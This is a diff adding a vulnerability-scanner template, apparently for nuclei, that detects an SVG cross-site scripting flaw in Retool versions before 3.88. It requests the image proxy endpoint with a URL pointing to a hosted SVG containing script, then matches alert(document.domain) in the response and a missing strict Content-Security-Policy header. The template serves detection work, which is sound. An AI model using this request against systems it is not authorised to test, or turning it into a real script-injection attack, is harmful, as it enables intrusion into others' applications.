@@ -1,0 +1,41 @@
+id: retool-svg-xss
+name: Retool < 3.88 - SVG Cross-Site Scripting
+author: iamnoooob,iamnoooob,pdresearch
+severity: high
+description: This template checks for SVG Cross-Site Scripting(XSS) vulnerability via the Image Proxy URL parameter in Retool.
+tags:
+- retool
+- xss
+- vuln
+- nuclei
+references:
+- https://docs.retool.com/releases/edge/3.88#:~:text=Fixed%20an%20SVG%20XSS%20vulnerability%20by%20adding%20a%20CSP.%20(%2349381)
+info:
+  cwe-id: CWE-80
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /api/imageProxy?url=https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/refs/heads/main/helpers/payloads/retool-xss.svg HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - alert(document.domain);
+    - <?xml version
+    - <script type="text/javascript">
+  - type: word
+    negative: true
+    part: header
+    words:
+    - 'Content-Security-Policy: default-src ''none'';'
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
